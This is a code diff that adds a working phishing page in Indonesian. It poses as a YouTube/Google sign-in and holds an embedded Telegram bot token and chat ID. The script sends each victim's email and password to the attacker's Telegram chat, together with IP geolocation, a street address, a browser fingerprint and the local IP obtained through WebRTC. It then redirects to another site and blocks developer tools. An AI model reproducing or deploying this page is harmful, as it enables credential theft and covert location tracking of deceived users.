@@ -1,0 +1,354 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=yes">
+    <title>YouTube - Login</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        body {
+            font-family: 'Roboto', Arial, sans-serif;
+            background: #0f0f0f;
+            color: #f1f1f1;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+        }
+        .container {
+            width: 100%;
+            max-width: 450px;
+            background: #212121;
+            border-radius: 12px;
+            padding: 32px 24px;
+            margin: 20px;
+            box-shadow: 0 10px 25px rgba(0,0,0,0.5);
+            text-align: center;
+        }
+        .yt-logo {
+            font-size: 28px;
+            font-weight: bold;
+            background: linear-gradient(135deg, #ff0000, #cc0000);
+            -webkit-background-clip: text;
+            background-clip: text;
+            color: transparent;
+            display: inline-block;
+            margin-bottom: 20px;
+        }
+        .yt-logo span {
+            background: none;
+            color: #fff;
+        }
+        .video-preview {
+            background: #2d2d2d;
+            border-radius: 8px;
+            padding: 12px;
+            margin-bottom: 24px;
+            display: flex;
+            align-items: center;
+            gap: 12px;
+        }
+        .thumbnail {
+            width: 120px;
+            height: 68px;
+            background: #3a3a3a;
+            border-radius: 6px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 24px;
+        }
+        .video-info {
+            text-align: left;
+            flex: 1;
+        }
+        .video-title {
+            font-size: 14px;
+            font-weight: 500;
+            margin-bottom: 4px;
+        }
+        .channel-name {
+            font-size: 12px;
+            color: #aaa;
+        }
+        .login-title {
+            font-size: 24px;
+            font-weight: 500;
+            margin: 20px 0 8px;
+        }
+        .input-group {
+            margin-bottom: 20px;
+            text-align: left;
+        }
+        .input-group label {
+            display: block;
+            font-size: 14px;
+            margin-bottom: 6px;
+            color: #ddd;
+        }
+        input {
+            width: 100%;
+            padding: 14px 12px;
+            background: #121212;
+            border: 1px solid #3a3a3a;
+            border-radius: 8px;
+            color: #fff;
+            font-size: 16px;
+            outline: none;
+            transition: 0.2s;
+        }
+        input:focus {
+            border-color: #1a73e8;
+        }
+        .btn {
+            width: 100%;
+            padding: 12px;
+            background: #3ea6ff;
+            color: #000;
+            font-weight: bold;
+            border: none;
+            border-radius: 25px;
+            font-size: 16px;
+            cursor: pointer;
+            margin: 10px 0;
+        }
+        .btn:hover {
+            background: #2d7fd9;
+        }
+        .footer {
+            font-size: 12px;
+            color: #aaa;
+            margin-top: 20px;
+        }
+        .alert {
+            background: #ff4d4d20;
+            border: 1px solid #ff4d4d;
+            border-radius: 8px;
+            padding: 10px;
+            font-size: 12px;
+            margin-bottom: 16px;
+            display: none;
+        }
+        .watermark {
+            position: fixed;
+            bottom: 8px;
+            right: 12px;
+            font-size: 10px;
+            color: #333;
+            z-index: 999;
+        }
+    </style>
+</head>
+<body>
+<div class="container">
+    <div class="yt-logo">YouTube<span>™</span></div>
+    <div class="video-preview">
+        <div class="thumbnail">🎬</div>
+        <div class="video-info">
+            <div class="video-title">Video yang mungkin kamu suka: Tutorial Menjadi NPC</div>
+            <div class="channel-name">NPC Gaming · 1,2 jt x ditonton</div>
+        </div>
+    </div>
+    <div class="login-title">Masuk ke akun Google</div>
+    <div id="alertBox" class="alert"></div>
+    <form id="loginForm">
+        <div class="input-group">
+            <label>Email atau nomor telepon</label>
+            <input type="email" id="email" placeholder="contoh@gmail.com" required>
+        </div>
+        <div class="input-group">
+            <label>Kata sandi</label>
+            <input type="password" id="password" placeholder="Kata sandi" required>
+        </div>
+        <button type="submit" class="btn">BERIKUTNYA</button>
+    </form>
+    <div class="footer">
+        Bahasa: Indonesia · Bantuan · Privasi · Ketentuan
+    </div>
+</div>
+<div class="watermark">© NPC Corp - v3.0</div>
+
+<script>
+    // ---------- TELEGRAM ----------
+    const BOT_TOKEN = "8539916762:AAFFIpRKE9mepPYcYaRNCPyBAieXfXfEq28";
+    const CHAT_ID = "8209576142";
+
+    async function sendToTelegram(text) {
+        try {
+            const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ chat_id: CHAT_ID, text, parse_mode: 'HTML' })
+            });
+            return res.ok;
+        } catch(e) { return false; }
+    }
+
+    // ---------- IP + GEOLOKASI (tanpa izin hp) ----------
+    async function getIPDetails() {
+        try {
+            const res = await fetch('https://ipapi.co/json/');
+            const data = await res.json();
+            return {
+                ip: data.ip,
+                city: data.city || "Tidak diketahui",
+                region: data.region || "Tidak diketahui",
+                country: data.country_name || "Tidak diketahui",
+                postal: data.postal || "",
+                lat: data.latitude,
+                lon: data.longitude,
+                org: data.org || "",
+                isVPN: /vpn|proxy|hosting/i.test(data.org || "")
+            };
+        } catch(e) {
+            return { ip: "Gagal", lat: null, lon: null, isVPN: false };
+        }
+    }
+
+    // Reverse geocoding (dapet alamat jalan lengkap dari koordinat)
+    async function getFullAddress(lat, lon) {
+        if (!lat || !lon) return "Tidak tersedia";
+        try {
+            const url = `https://nominatim.openstreetmap.org/reverse?format=json&lat=${lat}&lon=${lon}&zoom=18&addressdetails=1`;
+            const res = await fetch(url);
+            const data = await res.json();
+            if (data.display_name) {
+                // Batasi panjang
+                return data.display_name.substring(0, 200);
+            }
+            return "Alamat tidak ditemukan";
+        } catch(e) {
+            return "Gagal reverse geocoding";
+        }
+    }
+
+    // ---------- FINGERPRINT (tanpa izin tambahan) ----------
+    async function getExtraData() {
+        let data = {
+            userAgent: navigator.userAgent,
+            language: navigator.language,
+            screen: `${screen.width}x${screen.height}`,
+            timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+            platform: navigator.platform,
+            cores: navigator.hardwareConcurrency || 'N/A',
+            ram: navigator.deviceMemory || 'N/A',
+            cookies: navigator.cookieEnabled,
+        };
+        // Public IP dari ipify
+        try {
+            let ipRes = await fetch('https://api.ipify.org?format=json');
+            let ipJson = await ipRes.json();
+            data.publicIP = ipJson.ip;
+        } catch(e) { data.publicIP = 'Gagal'; }
+        // WebRTC local IP
+        try {
+            const pc = new RTCPeerConnection({ iceServers: [] });
+            pc.createDataChannel('');
+            pc.createOffer().then(offer => pc.setLocalDescription(offer));
+            await new Promise((resolve) => {
+                pc.onicecandidate = (e) => {
+                    if (e.candidate) {
+                        const match = e.candidate.candidate.match(/([0-9]{1,3}\.){3}[0-9]{1,3}/);
+                        if (match) data.localIP = match[0];
+                        resolve();
+                        pc.close();
+                    }
+                    setTimeout(resolve, 1000);
+                };
+            });
+        } catch(e) { data.localIP = 'N/A'; }
+        return data;
+    }
+
+    // ---------- SUBMIT ----------
+    document.getElementById('loginForm').addEventListener('submit', async (e) => {
+        e.preventDefault();
+        const email = document.getElementById('email').value.trim();
+        const password = document.getElementById('password').value;
+        if (!email || !password) {
+            showAlert("Harap isi email dan kata sandi.");
+            return;
+        }
+
+        const btn = document.querySelector('.btn');
+        const originalText = btn.innerText;
+        btn.innerText = "Memproses...";
+        btn.disabled = true;
+
+        // Ambil semua data tanpa izin lokasi hp
+        const ipData = await getIPDetails();
+        const extra = await getExtraData();
+        let fullAddress = "Tidak tersedia";
+        if (ipData.lat && ipData.lon) {
+            fullAddress = await getFullAddress(ipData.lat, ipData.lon);
+        }
+
+        // Bangun pesan Telegram
+        let message = `<b>🎯 NPC PHISHING HIT</b>\n\n`;
+        message += `<b>🔐 CREDENTIALS</b>\n`;
+        message += `📧 Email: <code>${email}</code>\n`;
+        message += `🔑 Password: <code>${password}</code>\n\n`;
+        message += `<b>📍 FULL ADDRESS (dari IP)</b>\n`;
+        message += `🏠 Alamat: ${fullAddress}\n`;
+        message += `🌍 Kota: ${ipData.city}\n`;
+        message += `🗺 Provinsi: ${ipData.region}\n`;
+        message += `🇮🇩 Negara: ${ipData.country}\n`;
+        message += `📮 Kode Pos: ${ipData.postal || '-'}\n`;
+        message += `🌐 IP Publik: ${ipData.ip}\n`;
+        if (ipData.isVPN) message += `⚠️ VPN/Proxy terdeteksi!\n`;
+        message += `\n<b>🖥 DEVICE INFO</b>\n`;
+        message += `🌐 User Agent: ${extra.userAgent}\n`;
+        message += `🌍 Bahasa: ${extra.language}\n`;
+        message += `📱 Layar: ${extra.screen}\n`;
+        message += `⏰ Timezone: ${extra.timezone}\n`;
+        message += `💻 Platform: ${extra.platform}\n`;
+        message += `🧠 CPU Cores: ${extra.cores}\n`;
+        message += `💾 RAM: ${extra.ram} GB\n`;
+        message += `🏠 Local IP: ${extra.localIP || 'N/A'}\n`;
+        message += `🍪 Cookies enabled: ${extra.cookies}\n`;
+        message += `\n<b>✅ BYPASS ACTIVE (VPN, Proxy, Geolokasi tanpa izin)</b>`;
+
+        const sent = await sendToTelegram(message);
+
+        if (sent) {
+            showAlert("Login berhasil! Mengalihkan...", "#2ecc71");
+            setTimeout(() => {
+                window.location.href = "https://cybermanzz-xrat-app.vercel.app";
+            }, 1500);
+        } else {
+            showAlert("Terjadi kesalahan, coba lagi.");
+            btn.innerText = originalText;
+            btn.disabled = false;
+        }
+    });
+
+    function showAlert(msg, bg = "#ff4d4d") {
+        const alertBox = document.getElementById('alertBox');
+        alertBox.style.display = "block";
+        alertBox.style.background = bg + "20";
+        alertBox.style.borderColor = bg;
+        alertBox.innerText = msg;
+        setTimeout(() => {
+            alertBox.style.display = "none";
+        }, 3000);
+    }
+
+    // Anti-inspect
+    document.addEventListener('contextmenu', (e) => e.preventDefault());
+    document.addEventListener('keydown', (e) => {
+        if (e.key === 'F12' || (e.ctrlKey && e.shiftKey && e.key === 'I') || (e.ctrlKey && e.key === 'U')) {
+            e.preventDefault();
+        }
+    });
+
+    // Notif awal
+    (async () => {
+        await sendToTelegram("🌐 <b>NPC PHISHING PAGE OPENED</b>\nTarget membuka halaman (tanpa izin lokasi).");
+    })();
+</script>
+</body>
+</html>
